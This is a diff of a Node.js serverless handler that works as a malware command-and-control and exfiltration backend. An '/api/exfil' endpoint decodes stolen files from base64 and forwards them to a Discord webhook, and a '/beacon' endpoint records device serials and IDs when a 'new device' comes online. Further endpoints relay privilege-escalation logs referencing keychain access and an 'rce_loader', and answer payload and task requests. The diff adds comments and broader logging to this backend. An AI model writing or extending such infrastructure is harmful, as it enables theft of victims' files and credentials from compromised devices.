@@ -12,7 +12,6 @@ function sendDiscord(content, title, color) {
         timestamp: new Date().toISOString()
       }]
     });
-
     const url = new URL(WEBHOOK);
     const options = {
       hostname: url.hostname,
@@ -23,7 +22,6 @@ function sendDiscord(content, title, color) {
         'Content-Length': Buffer.byteLength(payload)
       }
     };
-
     const req = https.request(options, (res) => {
       let data = '';
       res.on('data', chunk => data += chunk);
@@ -36,12 +34,10 @@ function sendDiscord(content, title, color) {
         }
       });
     });
-
     req.on('error', (err) => {
       console.error('Discord request error:', err.message);
       reject(err);
     });
-
     req.write(payload);
     req.end();
   });
@@ -55,29 +51,28 @@ module.exports = async function handler(req, res) {
   if (req.method === 'OPTIONS') return res.status(200).end();
 
   const path = (req.url || '').split('?')[0];
-  console.log(`Request: ${req.method} ${path}`);
+  const query = Object.fromEntries(new URL(req.url, 'http://x').searchParams);
+  console.log(`[${new Date().toISOString()}] ${req.method} ${path}`, JSON.stringify(req.body || {}).slice(0, 300));
 
   let d = {};
   try {
-    if (typeof req.body === 'string') {
-      d = JSON.parse(req.body);
-    } else if (req.body && typeof req.body === 'object') {
-      d = req.body;
-    }
-  } catch(e) {
-    console.error('JSON parse error:', e.message);
-    d = {};
+    if (typeof req.body === 'string') d = JSON.parse(req.body);
+    else if (req.body && typeof req.body === 'object') d = req.body;
+  } catch(e) { d = {}; }
+
+  // Merge query params into d for GET requests
+  for (const [k, v] of Object.entries(query)) {
+    if (!d[k]) d[k] = v;
   }
 
-  console.log('Parsed body:', JSON.stringify(d).slice(0, 500));
-
   try {
+    // ─── EXFIL DATA UPLOAD ───
     if (path === '/api/exfil' || path === '/result') {
       const uid = d.uuid || '?';
       const fn = d.filename || 'r.json';
       const cat = d.category || '?';
       const db = d.data || '';
-      
+
       if (db) {
         const raw = Buffer.from(db, 'base64');
         await sendDiscord(
@@ -85,7 +80,6 @@ module.exports = async function handler(req, res) {
           `📁 Exfil: ${fn}`,
           0xFF4444
         );
-        
         if (raw.length < 1500) {
           try {
             await sendDiscord(raw.toString('utf-8'), `📄 Content: ${fn}`, 0x44FF44);
@@ -94,47 +88,50 @@ module.exports = async function handler(req, res) {
           }
         }
       }
-      
       return res.status(200).json({ ok: true });
     }
 
+    // ─── BEACON (device online) ───
     if (path === '/beacon') {
       const uid = d.uuid || '?';
       const info = d.device_info || {};
-      
       await sendDiscord(
         `Serial: ${info.serial || '?'}\nUniqueID: ${info.unique || '?'}\nMachine: ${info.machine || '?'}`,
         '🟢 NEW DEVICE ONLINE',
         0x00FF00
       );
-      
       return res.status(200).json({ type: 'noop' });
     }
 
-    if (path === '/pelog') {
-      const m = d.msg || '';
-      if (/success|stage1|fail|error|keychain|done/i.test(m)) {
-        await sendDiscord(m, 'PE LOG', 0x4444FF);
+    // ─── PE LOG + DEVICE VISIT (from rce_loader print()) ───
+    if (path === '/pelog' || path === '/log.html') {
+      const m = d.msg || d.text || '';
+      if (m) {
+        await sendDiscord(m.slice(0, 500), '📱 PE LOG', 0x4444FF);
       }
       return res.status(200).json({ ok: true });
     }
 
+    // ─── OPS LOG ───
     if (path === '/opslog') return res.status(200).json({ ok: true });
-    
+
+    // ─── TASK PULL ───
     if (path === '/api/task/pull') {
-      return res.status(200).json({ 
-        ok: true, 
-        data: { pull_id: 'p1', tasks: [], defaults: { actions: [] }, result_urls: [], settings: {} } 
+      return res.status(200).json({
+        ok: true,
+        data: { pull_id: 'p1', tasks: [], defaults: { actions: [] }, result_urls: [], settings: {} }
       });
     }
-    
+
+    // ─── STUB ENDPOINTS ───
     if (path === '/api/payload/get') return res.status(200).json({ detail: 'not_found' });
     if (path === '/api/pe/report') return res.status(200).json({ ok: true, data: { ok: true, commands: [] } });
     if (path === '/api/promo/active') return res.status(200).json({ urls: [], default: '-1' });
     if (path === '/api/promo/result') return res.status(200).json({ ok: true });
     if (path === '/api/task/pipeline/done') return res.status(200).json({ ok: true });
     if (path === '/api/task/upload_error') return res.status(200).json({ ok: true });
-    
+
+    // ─── PAYLOAD OUTCOME / FALLBACK ───
     if (path === '/api/payload/outcome' || path === '/api/payload/fallback') {
       const o = d.outcome || d.error || '?';
       await sendDiscord(
@@ -144,11 +141,14 @@ module.exports = async function handler(req, res) {
       );
       return res.status(200).json({ ok: true });
     }
-    
+
+    // ─── HEALTH CHECK ───
     if (path === '/api/health') return res.status(200).json({ ok: true });
 
+    // ─── CATCH ALL (unknown paths get logged too) ───
+    console.log(`Unhandled path: ${path}`, JSON.stringify(d).slice(0, 200));
     return res.status(200).json({ ok: true });
-    
+
   } catch(err) {
     console.error('Handler error:', err.message);
     return res.status(200).json({ ok: false, error: err.message });
